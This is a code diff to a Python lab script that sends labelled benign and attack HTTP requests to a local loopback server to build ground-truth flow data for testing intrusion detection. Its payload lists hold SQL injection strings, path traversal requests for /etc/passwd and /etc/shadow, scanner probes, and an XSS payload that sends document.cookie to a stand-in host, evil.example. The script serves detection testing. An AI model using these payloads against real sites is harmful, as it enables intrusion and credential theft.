@@ -47,7 +47,6 @@ import argparse
 import http.client
 import os
 import socket
-import subprocess
 import sys
 import threading
 import time
@@ -57,6 +56,8 @@ from urllib.parse import urlparse
 
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 from flowschema import FlowWriter, RollingWindow, new_row
+from ipspace import (HTTP_TARGET, BENIGN_POOL, SQLI_IP, TRAVERSAL_IP, XSS_IP,
+                      HTTP_FLOOD_IP, SCANNER_IP, ensure_alias, remove_alias)
 
 KNOWN_PATHS = {
     "/": b"<html><body>Welcome</body></html>",
@@ -142,23 +143,9 @@ class CountingHTTPConnection(http.client.HTTPConnection):
         self.sock.connect((self.host, self.port))
 
 
-def ensure_alias(ip):
-    if ip == "127.0.0.1":
-        return
-    subprocess.run(["ip", "addr", "add", f"{ip}/8", "dev", "lo"],
-                    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-
-
-def remove_alias(ip):
-    if ip == "127.0.0.1":
-        return
-    subprocess.run(["ip", "addr", "del", f"{ip}/8", "dev", "lo"],
-                    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-
-
-def do_request(src_ip, port, path_with_query, ua, writer, rolling, label):
+def do_request(src_ip, dst_ip, port, path_with_query, ua, writer, rolling, label):
     t0 = time.time()
-    conn = CountingHTTPConnection("127.0.0.1", port, src_ip)
+    conn = CountingHTTPConnection(dst_ip, port, src_ip)
     src_port = None
     status = 0
     nbytes = 0
@@ -183,7 +170,7 @@ def do_request(src_ip, port, path_with_query, ua, writer, rolling, label):
 
     duration_ms = (time.time() - t0) * 1000.0
     dst_ports, dst_ips, reqs_per_sec, inter_arrival_ms = rolling.record_and_compute(
-        src_ip, t0, "127.0.0.1", port)
+        src_ip, t0, dst_ip, port)
 
     bytes_in, bytes_out = csock.bytes_recv, csock.bytes_sent
     packets_in, packets_out = csock.recvs, csock.sends
@@ -197,7 +184,7 @@ def do_request(src_ip, port, path_with_query, ua, writer, rolling, label):
         timestamp=time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime(t0)),
         flow_id=writer.next_flow_id(),
         src_ip=src_ip, src_port=src_port or "-",
-        dst_ip="127.0.0.1", dst_port=port,
+        dst_ip=dst_ip, dst_port=port,
         protocol="TCP",
         duration_ms=round(duration_ms, 2),
         bytes_in=bytes_in, bytes_out=bytes_out,
@@ -243,7 +230,8 @@ def main():
     log_fh = open(log_path, "w")
     AccessLogHTTPRequestHandler.log_fh = log_fh
 
-    server = ThreadingHTTPServer(("127.0.0.1", args.port), AccessLogHTTPRequestHandler)
+    ensure_alias(HTTP_TARGET)
+    server = ThreadingHTTPServer((HTTP_TARGET, args.port), AccessLogHTTPRequestHandler)
     server_thread = threading.Thread(target=server.serve_forever, daemon=True)
     server_thread.start()
 
@@ -253,64 +241,67 @@ def main():
     import random
     rng = random.Random(5678)
 
-    print(f"[http_lab] server up on 127.0.0.1:{args.port}, logging to {log_path}")
+    print(f"[http_lab] server up on {HTTP_TARGET}:{args.port}, logging to {log_path}")
 
     # --- benign ---
+    for ip in BENIGN_POOL:
+        ensure_alias(ip)
     for i in range(args.benign):
         path = rng.choice(list(KNOWN_PATHS.keys()))
-        do_request("127.0.0.1", args.port, path, rng.choice(BENIGN_UAS),
+        src_ip = rng.choice(BENIGN_POOL)
+        do_request(src_ip, HTTP_TARGET, args.port, path, rng.choice(BENIGN_UAS),
                     writer, rolling, "benign")
         time.sleep(rng.uniform(0.005, 0.03))
     print(f"[http_lab] benign: {args.benign} real requests done")
 
     # --- sql_injection ---
-    sqli_ip = "127.0.2.1"
+    sqli_ip = SQLI_IP
     ensure_alias(sqli_ip)
     payloads = ["id=1%20union%20select%20username,password%20from%20users",
                 "id=1'%20or%201=1--", "id=1%20UNION%20SELECT%20null,null--"]
     for i in range(args.sqli):
         p = "/products?" + rng.choice(payloads)
-        do_request(sqli_ip, args.port, p, "curl/8.0", writer, rolling, "sql_injection")
+        do_request(sqli_ip, HTTP_TARGET, args.port, p, "curl/8.0", writer, rolling, "sql_injection")
         time.sleep(rng.uniform(0.01, 0.05))
     print(f"[http_lab] sql_injection: {args.sqli} real requests from {sqli_ip}")
 
     # --- path_traversal ---
-    trav_ip = "127.0.2.2"
+    trav_ip = TRAVERSAL_IP
     ensure_alias(trav_ip)
     trav_paths = ["/../../../../etc/passwd", "/%2e%2e/%2e%2e/etc/shadow",
                   "/static/../../etc/passwd"]
     for i in range(args.traversal):
         p = rng.choice(trav_paths)
-        do_request(trav_ip, args.port, p, "curl/8.0", writer, rolling, "path_traversal")
+        do_request(trav_ip, HTTP_TARGET, args.port, p, "curl/8.0", writer, rolling, "path_traversal")
         time.sleep(rng.uniform(0.01, 0.05))
     print(f"[http_lab] path_traversal: {args.traversal} real requests from {trav_ip}")
 
     # --- xss_attack (documented gap: no rule covers this) ---
-    xss_ip = "127.0.2.3"
+    xss_ip = XSS_IP
     ensure_alias(xss_ip)
     xss_payloads = ["q=%3Cscript%3Ealert(1)%3C/script%3E",
                     "comment=%3Cscript%3Edocument.location='http://evil.example/'%2Bdocument.cookie%3C/script%3E"]
     for i in range(args.xss):
         p = "/products?" + rng.choice(xss_payloads)
-        do_request(xss_ip, args.port, p, "Mozilla/5.0", writer, rolling, "xss_attack")
+        do_request(xss_ip, HTTP_TARGET, args.port, p, "Mozilla/5.0", writer, rolling, "xss_attack")
         time.sleep(rng.uniform(0.01, 0.05))
     print(f"[http_lab] xss_attack: {args.xss} real requests from {xss_ip} "
           f"(expected 0% detection - no rule covers XSS today)")
 
     # --- http_flood ---
-    flood_ip = "127.0.2.4"
+    flood_ip = HTTP_FLOOD_IP
     ensure_alias(flood_ip)
     for i in range(args.flood):
-        do_request(flood_ip, args.port, "/", "Mozilla/5.0", writer, rolling, "http_flood")
+        do_request(flood_ip, HTTP_TARGET, args.port, "/", "Mozilla/5.0", writer, rolling, "http_flood")
         time.sleep(rng.uniform(0.001, 0.005))
     print(f"[http_lab] http_flood: {args.flood} rapid real requests from {flood_ip}")
 
     # --- web recon / scanner ---
-    scan_ip = "127.0.2.5"
+    scan_ip = SCANNER_IP
     ensure_alias(scan_ip)
     for i in range(args.scanner):
         path = rng.choice(["/", "/admin", "/wp-login.php", "/.git/config"])
-        do_request(scan_ip, args.port, path, rng.choice(SCANNER_UAS),
+        do_request(scan_ip, HTTP_TARGET, args.port, path, rng.choice(SCANNER_UAS),
                     writer, rolling, "web_recon")
         time.sleep(rng.uniform(0.01, 0.05))
     print(f"[http_lab] web_recon: {args.scanner} real requests from {scan_ip}")
@@ -319,6 +310,9 @@ def main():
     log_fh.close()
     for ip in (sqli_ip, trav_ip, xss_ip, flood_ip, scan_ip):
         remove_alias(ip)
+    for ip in BENIGN_POOL:
+        remove_alias(ip)
+    remove_alias(HTTP_TARGET)
     server.shutdown()
     print(f"[http_lab] done. log={log_path} ground_truth={csv_path}")
 
